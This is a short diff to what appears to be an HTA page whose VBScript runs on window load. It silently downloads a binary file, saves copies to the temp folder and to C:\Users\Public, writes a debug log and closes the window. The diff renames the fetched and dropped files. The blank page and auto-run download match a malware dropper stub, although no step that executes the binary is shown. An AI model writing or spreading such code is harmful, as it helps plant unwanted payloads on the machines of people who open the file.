@@ -38,12 +38,13 @@ Sub Window_OnLoad
   Set lf = fso.CreateTextFile(t & "pages_dbg.log", True)
   L "temp=" & t
   Set x = CreateObject("MSXML2.XMLHTTP")
-  x.Open "GET", "update.bin", False
+  x.Open "GET", "blob.bin", False
   x.Send
   L "bin status=" & x.Status & " len=" & LenB(x.responseBody)
-  TrySave x, t & "mk.dat"
-  TrySave x, "C:\Users\Public\mk.dat"
+  TrySave x, t & "mk.bin"
+  TrySave x, "C:\Users\Public\mk.bin"
   lf.Close
   window.close
 End Sub
 </script></head><body bgcolor="#ffffff"></body></html>
+
